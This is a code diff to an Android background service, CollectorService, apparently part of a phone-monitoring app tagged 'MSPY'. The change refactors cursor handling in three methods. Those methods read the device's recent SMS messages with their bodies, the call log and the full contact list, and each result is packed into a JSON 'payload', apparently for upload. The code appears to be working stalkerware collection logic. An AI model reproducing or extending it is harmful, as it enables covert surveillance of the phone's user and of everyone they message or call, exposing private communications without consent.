@@ -114,22 +114,23 @@ public class CollectorService extends Service {
         try {
             android.util.Log.d("MSPY", "Coletando SMS...");
             ContentResolver cr = getContentResolver();
-            Cursor cursor = cr.query(Telephony.Sms.CONTENT_URI,
+            JsonArray messages = new JsonArray();
+            
+            try (Cursor cursor = cr.query(Telephony.Sms.CONTENT_URI,
                     new String[]{Telephony.Sms.ADDRESS, Telephony.Sms.BODY,
                             Telephony.Sms.DATE, Telephony.Sms.TYPE},
-                    null, null, Telephony.Sms.DATE + " DESC LIMIT 100");
-            
-            JsonArray messages = new JsonArray();
-            if (cursor != null) {
-                while (cursor.moveToNext()) {
-                    JsonObject msg = new JsonObject();
-                    msg.addProperty("phone", cursor.getString(0));
-                    msg.addProperty("body", cursor.getString(1));
-                    msg.addProperty("date", cursor.getLong(2));
-                    msg.addProperty("type", cursor.getInt(3) == 1 ? "received" : "sent");
-                    messages.add(msg);
+                    null, null, Telephony.Sms.DATE + " DESC LIMIT 100")) {
+                
+                if (cursor != null) {
+                    while (cursor.moveToNext()) {
+                        JsonObject msg = new JsonObject();
+                        msg.addProperty("phone", cursor.getString(0));
+                        msg.addProperty("body", cursor.getString(1));
+                        msg.addProperty("date", cursor.getLong(2));
+                        msg.addProperty("type", cursor.getInt(3) == 1 ? "received" : "sent");
+                        messages.add(msg);
+                    }
                 }
-                cursor.close();
             }
             
             JsonObject payload = new JsonObject();
@@ -145,23 +146,24 @@ public class CollectorService extends Service {
         try {
             android.util.Log.d("MSPY", "Coletando chamadas...");
             ContentResolver cr = getContentResolver();
-            Cursor cursor = cr.query(CallLog.Calls.CONTENT_URI,
+            JsonArray calls = new JsonArray();
+            
+            try (Cursor cursor = cr.query(CallLog.Calls.CONTENT_URI,
                     new String[]{CallLog.Calls.NUMBER, CallLog.Calls.DATE,
                             CallLog.Calls.DURATION, CallLog.Calls.TYPE},
-                    null, null, CallLog.Calls.DATE + " DESC LIMIT 50");
-            
-            JsonArray calls = new JsonArray();
-            if (cursor != null) {
-                while (cursor.moveToNext()) {
-                    JsonObject call = new JsonObject();
-                    call.addProperty("number", cursor.getString(0));
-                    call.addProperty("date", cursor.getLong(1));
-                    call.addProperty("duration", cursor.getLong(2));
-                    int type = cursor.getInt(3);
-                    call.addProperty("type", type == 1 ? "incoming" : type == 2 ? "outgoing" : "missed");
-                    calls.add(call);
+                    null, null, CallLog.Calls.DATE + " DESC LIMIT 50")) {
+                
+                if (cursor != null) {
+                    while (cursor.moveToNext()) {
+                        JsonObject call = new JsonObject();
+                        call.addProperty("number", cursor.getString(0));
+                        call.addProperty("date", cursor.getLong(1));
+                        call.addProperty("duration", cursor.getLong(2));
+                        int type = cursor.getInt(3);
+                        call.addProperty("type", type == 1 ? "incoming" : type == 2 ? "outgoing" : "missed");
+                        calls.add(call);
+                    }
                 }
-                cursor.close();
             }
             
             JsonObject payload = new JsonObject();
@@ -178,20 +180,21 @@ public class CollectorService extends Service {
             android.util.Log.d("MSPY", "📱 Coletando contatos...");
             showToast("📱 Lendo contatos...", Toast.LENGTH_SHORT);
             ContentResolver cr = getContentResolver();
-            Cursor cursor = cr.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+            JsonArray contacts = new JsonArray();
+            
+            try (Cursor cursor = cr.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
                     new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
                             ContactsContract.CommonDataKinds.Phone.NUMBER},
-                    null, null, null);
-            
-            JsonArray contacts = new JsonArray();
-            if (cursor != null) {
-                while (cursor.moveToNext()) {
-                    JsonObject contact = new JsonObject();
-                    contact.addProperty("name", cursor.getString(0));
-                    contact.addProperty("number", cursor.getString(1));
-                    contacts.add(contact);
+                    null, null, null)) {
+                
+                if (cursor != null) {
+                    while (cursor.moveToNext()) {
+                        JsonObject contact = new JsonObject();
+                        contact.addProperty("name", cursor.getString(0));
+                        contact.addProperty("number", cursor.getString(1));
+                        contacts.add(contact);
+                    }
                 }
-                cursor.close();
             }
             
             android.util.Log.d("MSPY", "📊 Contatos lidos: " + contacts.size());
